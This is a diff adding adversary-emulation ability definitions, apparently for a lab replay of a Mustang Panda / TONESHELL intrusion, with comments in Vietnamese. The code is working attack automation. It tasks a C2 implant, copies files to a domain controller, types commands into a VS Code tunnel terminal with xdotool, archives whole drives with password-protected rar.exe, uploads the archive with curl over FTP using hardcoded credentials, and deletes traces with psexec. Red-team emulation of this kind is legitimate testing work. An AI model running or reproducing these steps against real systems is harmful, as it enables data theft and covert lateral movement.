+        cleanup: 'CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell - bo qua cleanup"; exit 0; fi; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 50, "timeout": 90, "args": "cmd /c del /f /q \"C:\\Users\\#{user.name}\\Downloads\\files.txt\""}'' || exit 1; sleep 3; echo ''cleanup 6a: da xoa files.txt'''
+- id: 00000000-0000-4000-8000-000000000016
+  name: MP-6b WinRAR collect from file server
+  description: 'T1560.001 - rar.exe nen du lieu file server thanh phan doan 250MB [v3: Phuong an B - xdotool go lenh vao terminal VS Code tunnel (parent=Code.exe); khoi {67..70}]'
+  tactic: collection
+  technique:
+    attack_id: T1560.001
+    name: Archive via Utility
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 21, "args": "cmd /c copy C:\\Users\\#{user.name}\\Downloads\\files.txt \\\\#{dc.ip}\\C$\\Windows\\Temp\\files.txt /y"}'' || exit 1; sleep 5; export DISPLAY=:0; export XAUTHORITY=${XAUTHORITY:-$HOME/.Xauthority}; WID=$(xdotool search --onlyvisible --name ''Visual Studio Code.*Mozilla Firefox'' | head -n 1); if [ -z "$WID" ]; then nohup firefox --new-window ''https://vscode.dev/tunnel/WIN-SERVER'' > /dev/null 2>&1 < /dev/null & sleep 60; WID=$(xdotool search --onlyvisible --name ''Visual Studio Code.*Mozilla Firefox'' | head -n 1); fi; xdotool windowactivate --sync $WID 2>/dev/null; sleep 3; xdotool mousemove 800 700 click 1; sleep 5; xdotool key Return; sleep 1; printf %s ''67..70 | %{ $drive = [char]$_; & "C:\Program Files\WinRAR\rar.exe" a -r -v250m -hp#{rar.password} -x*\appdata\ -x*\ProgramData\* -x*\Recovery\* -x''\''''*\System Volume Information\*''\'''' -x''\''''*\$RECYCLE.BIN\*''\'''' -x''\''''*\Program Files\*''\'''' -x''\''''*\Program Files (x86)\*''\'''' -x*\Windows\* -x*\Python312\* -x*\crash_dumps\* -x*\PerfLogs\* -n@"C:\Windows\Temp\files.txt" "C:\Windows\Temp\${drive}.rar" "${drive}:\*" }'' > /tmp/mp_cmd_6b.txt; xdotool type --delay 25 --file /tmp/mp_cmd_6b.txt; xdotool key Return; sleep 60; echo ''MP-6b: WinRAR thu thap C-F (path local tren DC)'''
+        timeout: 420
+        cleanup: 'CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell - bo qua cleanup"; exit 0; fi; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 58, "timeout": 120, "args": "cmd /c psexec \\\\#{dc.ip} -accepteula cmd /c \"del /f /q C:\\Windows\\Temp\\C.part*.rar & del /f /q C:\\Windows\\Temp\\C.rar & del /f /q C:\\Windows\\Temp\\files.txt\""}'' || exit 1; sleep 3; echo ''cleanup 6b: da xoa archive C.part*.rar + files.txt tren DC (ban exfil tren kali giu lai lam bang chung)'''
+- id: 00000000-0000-4000-8000-000000000017
+  name: MP-6c Curl FTP exfiltration
+  description: 'T1048.003 - curl -T day RAR len FTP voi credentials tren command line [v3: Phuong an B - xdotool go lenh vao terminal VS Code tunnel (parent=Code.exe); khoi {67..70}]'
+  tactic: exfiltration
+  technique:
+    attack_id: T1048.003
+    name: Exfiltration Over Unencrypted Non-C2 Protocol
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'set -o pipefail; CS=/opt/kalidev/mustang_panda/Resources/controlServer; VID=$(python3 $CS/get_vid.py "#{ws.hostname}"); if [ -z "$VID" ]; then echo "khong co session toneshell cho #{ws.hostname} - bo qua"; exit 0; fi; echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; echo "--- Cho rar xuat hien tren DC (toi da 10 phut):"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 22, "timeout": 660, "args": "powershell -c for($i=0;$i -lt 20;$i++) { $f = Get-ChildItem \\\\#{dc.ip}\\C$\\Windows\\Temp\\C*.rar -ErrorAction SilentlyContinue; if($f) { $f | Format-List Name,Length; break }; Start-Sleep 30 }"}'' || exit 1; sleep 5; export DISPLAY=:0; export XAUTHORITY=${XAUTHORITY:-$HOME/.Xauthority}; WID=$(xdotool search --onlyvisible --name ''Visual Studio Code.*Mozilla Firefox'' | head -n 1); if [ -z "$WID" ]; then nohup firefox --new-window ''https://vscode.dev/tunnel/WIN-SERVER'' > /dev/null 2>&1 < /dev/null & sleep 60; WID=$(xdotool search --onlyvisible --name ''Visual Studio Code.*Mozilla Firefox'' | head -n 1); fi; xdotool windowactivate --sync $WID 2>/dev/null; sleep 3; xdotool mousemove 800 700 click 1; sleep 5; xdotool key Return; sleep 1; printf %s ''curl.exe -v -T "C:\Windows\Temp\C.rar" ftp://ftp_user:Gracious-Coat:123@192.168.80.132/do/ --ftp-create-dirs'' > /tmp/mp_cmd_6c.txt; xdotool type --delay 25 --file /tmp/mp_cmd_6c.txt; xdotool key Return; sleep 45; echo "--- Ket qua curl tren DC:"; python3 $CS/evalsC2client.py --set-and-complete-task $VID ''{"id": 5, "taskNum": 25, "timeout": 360, "args": "powershell -c for($i=0;$i -lt 12;$i++) { if(Test-Path \\\\#{dc.ip}\\C$\\Windows\\Temp\\curl_result.txt) { Get-Content \\\\#{dc.ip}\\C$\\Windows\\Temp\\curl_result.txt; break }; Start-Sleep 25 }"}''; sleep 5; echo ''MP-6c: da go lenh upload rar qua terminal tunnel win-server'''
+        timeout: 900
+- id: 00000000-0000-4000-8000-000000000018
+  name: MP-0b Get Toneshell victim_id
+  description: Do session ID dang hoat dong tren controlServer va luu vao /tmp/toneshell_vid
+  tactic: resource-development
+  technique:
+    attack_id: T1584.004
+    name: 'Acquire Infrastructure: Server'
+  repeatable: false
+  platforms:
+    linux:
+      sh:
+        command: 'if [ -s /tmp/toneshell_vid ]; then echo "VID da ton tai: $(cat /tmp/toneshell_vid) - bo qua (0b chi chay 1 lan)"; exit 0; fi; VID=$(curl -s -m 5 http://127.0.0.1:9999/api/v1.0/sessions | grep -oE ''[0-9a-f]{32}'' | head -n 1); if [ -z "$VID" ]; then echo "No session - Toneshell chua beacon"; else echo "$VID" > /tmp/toneshell_vid; echo "victim_id=$VID"; fi'
+        timeout: 30
